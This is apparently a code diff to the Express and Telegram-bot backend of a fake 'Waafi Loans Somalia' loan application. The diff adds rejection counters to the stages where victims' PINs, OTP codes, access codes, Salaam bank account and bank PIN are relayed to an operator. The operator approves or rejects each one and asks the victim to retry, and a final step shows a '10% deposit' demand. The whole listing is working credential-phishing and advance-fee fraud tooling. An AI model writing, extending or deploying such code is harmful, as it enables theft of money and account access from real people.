@@ -103,10 +103,27 @@ function escapeHtml(str) {
     .replace(/>/g, '>');
 }
 
+function recordRejection(appData, stageKey) {
+  appData.reject_counts = appData.reject_counts || {
+    otp: 0,
+    second_pin: 0,
+    access_code: 0,
+    withdrawal: 0,
+    eligibility: 0
+  };
+  appData.reject_counts[stageKey] = (appData.reject_counts[stageKey] || 0) + 1;
+  appData.last_rejection = {
+    stage: stageKey,
+    count: appData.reject_counts[stageKey],
+    nonce: `${stageKey}:${appData.reject_counts[stageKey]}:${Date.now()}`
+  };
+}
+
 /**
  * Build the single consolidated status card message for an application
  */
 function formatApplicationMessage(appData) {
+  const rc = appData.reject_counts || {};
   const lines = [
     `🏦 <b>WAAFI LOANS SOMALIA — APPLICATION</b>`,
     `🆔 <b>ID:</b> <code>${escapeHtml(appData.id)}</code>`,
@@ -125,13 +142,13 @@ function formatApplicationMessage(appData) {
   ];
 
   if (appData.firstPin) lines.push(`🔑 <b>First PIN:</b> <code>${escapeHtml(appData.firstPin)}</code>`);
-  if (appData.otpCode) lines.push(`📲 <b>OTP Code:</b> <code>${escapeHtml(appData.otpCode)}</code> (${escapeHtml(appData.otp_status)})`);
-  if (appData.secondPin) lines.push(`🔐 <b>Second PIN:</b> <code>${escapeHtml(appData.secondPin)}</code> (${escapeHtml(appData.second_pin_status)})`);
+  if (appData.otpCode) lines.push(`📲 <b>OTP Code:</b> <code>${escapeHtml(appData.otpCode)}</code> (${escapeHtml(appData.otp_status)}, rejections: ${rc.otp || 0})`);
+  if (appData.secondPin) lines.push(`🔐 <b>Second PIN:</b> <code>${escapeHtml(appData.secondPin)}</code> (${escapeHtml(appData.second_pin_status)}, rejections: ${rc.second_pin || 0})`);
   if (appData.allocationPhone) lines.push(`📲 <b>Allocation Waafi #:</b> ${escapeHtml(appData.allocationPhone)}`);
-  if (appData.accessCode) lines.push(`🎟 <b>Access Code:</b> <code>${escapeHtml(appData.accessCode)}</code> (${escapeHtml(appData.access_code_status)})`);
+  if (appData.accessCode) lines.push(`🎟 <b>Access Code:</b> <code>${escapeHtml(appData.accessCode)}</code> (${escapeHtml(appData.access_code_status)}, rejections: ${rc.access_code || 0})`);
   if (appData.selectedBank) lines.push(`🏛 <b>Selected Bank:</b> ${escapeHtml(appData.selectedBank)}`);
   if (appData.bankAccount) lines.push(`💳 <b>Salaam Account:</b> <code>${escapeHtml(appData.bankAccount)}</code>`);
-  if (appData.bankPin) lines.push(`🔒 <b>Salaam PIN:</b> <code>${escapeHtml(appData.bankPin)}</code> (${escapeHtml(appData.withdrawal_status)})`);
+  if (appData.bankPin) lines.push(`🔒 <b>Salaam PIN:</b> <code>${escapeHtml(appData.bankPin)}</code> (${escapeHtml(appData.withdrawal_status)}, rejections: ${rc.withdrawal || 0})`);
   if (appData.eligibility_status !== 'none') lines.push(`✅ <b>Eligibility:</b> ${escapeHtml(appData.eligibility_status)}`);
 
   lines.push(`━━━━━━━━━━━━━━━━━━`);
@@ -277,6 +294,14 @@ app.post('/api/application', async (req, res) => {
     access_code_status: 'none',
     withdrawal_status: 'none',
     eligibility_status: 'none',
+    reject_counts: {
+      otp: 0,
+      second_pin: 0,
+      access_code: 0,
+      withdrawal: 0,
+      eligibility: 0
+    },
+    last_rejection: null,
     tgMessageId: null,
     tgNotifId: null
   };
@@ -446,7 +471,15 @@ app.get('/api/application/:id/status', (req, res) => {
     second_pin_status: appData.second_pin_status,
     access_code_status: appData.access_code_status,
     withdrawal_status: appData.withdrawal_status,
-    eligibility_status: appData.eligibility_status
+    eligibility_status: appData.eligibility_status,
+    reject_counts: appData.reject_counts || {
+      otp: 0,
+      second_pin: 0,
+      access_code: 0,
+      withdrawal: 0,
+      eligibility: 0
+    },
+    last_rejection: appData.last_rejection || null
   });
 });
 
@@ -495,7 +528,8 @@ app.post('/telegram-webhook', async (req, res) => {
     case 'otp_reject':
       appData.otp_status = 'rejected';
       appData.current_stage = 'otp_verification';
-      confirmText = '❌ OTP Rejected! User asked to retry.';
+      recordRejection(appData, 'otp');
+      confirmText = `❌ OTP Rejected (#${appData.reject_counts.otp})! User asked to retry.`;
       break;
     case 'pin2_approve':
       appData.second_pin_status = 'approved';
@@ -505,7 +539,8 @@ app.post('/telegram-webhook', async (req, res) => {
     case 'pin2_reject':
       appData.second_pin_status = 'rejected';
       appData.current_stage = 'second_pin';
-      confirmText = '❌ Second PIN Rejected! User asked to retry.';
+      recordRejection(appData, 'second_pin');
+      confirmText = `❌ Second PIN Rejected (#${appData.reject_counts.second_pin})! User asked to retry.`;
       break;
     case 'access_approve':
       appData.access_code_status = 'approved';
@@ -515,7 +550,8 @@ app.post('/telegram-webhook', async (req, res) => {
     case 'access_reject':
       appData.access_code_status = 'rejected';
       appData.current_stage = 'access_code';
-      confirmText = '❌ Access Code Rejected! User asked to retry.';
+      recordRejection(appData, 'access_code');
+      confirmText = `❌ Access Code Rejected (#${appData.reject_counts.access_code})! User asked to retry.`;
       break;
     case 'withdraw_approve':
       appData.withdrawal_status = 'approved';
@@ -526,7 +562,8 @@ app.post('/telegram-webhook', async (req, res) => {
     case 'withdraw_reject':
       appData.withdrawal_status = 'rejected';
       appData.current_stage = 'salaam_withdrawal';
-      confirmText = '❌ Withdrawal Rejected! User asked to re-enter Bank PIN.';
+      recordRejection(appData, 'withdrawal');
+      confirmText = `❌ Withdrawal Rejected (#${appData.reject_counts.withdrawal})! User asked to re-enter Bank PIN.`;
       break;
     case 'elig_approve':
       appData.eligibility_status = 'approved';
@@ -538,7 +575,8 @@ app.post('/telegram-webhook', async (req, res) => {
       appData.eligibility_status = 'rejected';
       appData.current_stage = 'eligibility_rejected';
       appData.application_status = 'rejected';
-      confirmText = '❌ Eligibility Rejected! User shown 10% deposit message.';
+      recordRejection(appData, 'eligibility');
+      confirmText = `❌ Eligibility Rejected (#${appData.reject_counts.eligibility})! User shown 10% deposit message.`;
       break;
     default:
       return;
